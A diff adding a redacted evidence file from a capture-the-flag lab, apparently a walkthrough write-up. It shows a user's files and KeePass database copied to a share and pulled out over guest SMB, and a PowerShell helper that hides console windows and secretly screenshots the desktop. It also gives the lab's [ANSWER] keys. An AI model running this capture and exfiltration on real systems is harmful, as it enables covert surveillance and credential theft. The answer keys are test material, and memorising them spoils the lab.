@@ -1,0 +1,74 @@
+Evasive (HackSmarter Labs) — Redacted Evidence: Exfiltration and KeePass Desktop
+=================================================================================
+
+Host: 10.0.17.193 (winserver01.hs)
+Source: lab console transcript, sanitized for public release.
+
+Staging files on the docs share
+-------------------------------
+C:\Windows\Tasks\mail> copy C:\Users\alfonso\Desktop\merger_info.pdf C:\Docs
+        1 file(s) copied.
+
+C:\Windows\Tasks\mail> copy C:\Users\alfonso\Documents\Database.kdbx C:\Docs
+        1 file(s) copied.
+
+C:\Windows\Tasks\mail> copy C:\Users\alfonso\Documents\mail.ps1 C:\Docs
+        1 file(s) copied.
+
+Retrieving via guest SMB
+------------------------
+$ printf 'get merger_info.pdf\nget Database.kdbx\nget mail.ps1\n' | \
+    smbclient //10.0.17.193/docs -U 'guest%'
+getting file \merger_info.pdf of size 1604 as merger_info.pdf
+getting file \Database.kdbx of size 2423 as Database.kdbx
+getting file \mail.ps1 of size 133 as mail.ps1
+
+merger_info.pdf
+---------------
+$ pdftotext merger_info.pdf -
+Hello Boss:
+I have asked Roger to finalize the program so that we can merge the data from the company
+we are buying.
+The stock value of our company will go up on once we buy the AI is the Future Corp
+Sincerely,
+Alfonso
+
+[ANSWER] Company being bought: AI is the Future Corp
+
+Hidden console screenshot through the alfonso shell
+---------------------------------------------------
+A PowerShell screenshot helper was downloaded from the attacker web
+server (address redacted as <ATTACKER_IP>) and executed in alfonso's
+session. It hides the shell windows, then captures the primary screen
+to C:\Docs:
+
+Add-Type -AssemblyName System.Windows.Forms
+Add-Type -AssemblyName System.Drawing
+# ... hide 0xb0b/cmd/powershell/conhost main windows ...
+$bounds = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
+$bmp = New-Object System.Drawing.Bitmap $bounds.Width, $bounds.Height
+$graphics = [System.Drawing.Graphics]::FromImage($bmp)
+$graphics.CopyFromScreen($bounds.Location, [System.Drawing.Point]::Empty, $bounds.Size)
+$bmp.Save('C:\Docs\screen2.png', [System.Drawing.Imaging.ImageFormat]::Png)
+
+$ smbclient //10.0.17.193/docs -U 'guest%' -c 'get screen2.png'
+getting file \screen2.png of size 309034 as screen2.png
+
+Result: the captured desktop shows the unlocked KeePass window open in
+alfonso's active console session. The visible entry contains the credit
+card number:
+
+1234-5555-6666-8521
+
+[ANSWER] Credit card number of the compromised user: 1234-5555-6666-8521
+
+Notes
+-----
+- `Database.kdbx` (KeePass database) is NOT published; only the fact that
+  it was readable and the visible credit card number from the session are shown.
+- `mail.ps1` was the mail-processing script that opened mailed attachments;
+  its contents are not required for the answer and are not reproduced.
+- The attacker VPN address and screenshot helper fetch URL are redacted as
+  <ATTACKER_IP>.
+- Raw screenshot files and the KeePass database remain outside the repository;
+  the published image is a cropped view of the credit card entry.
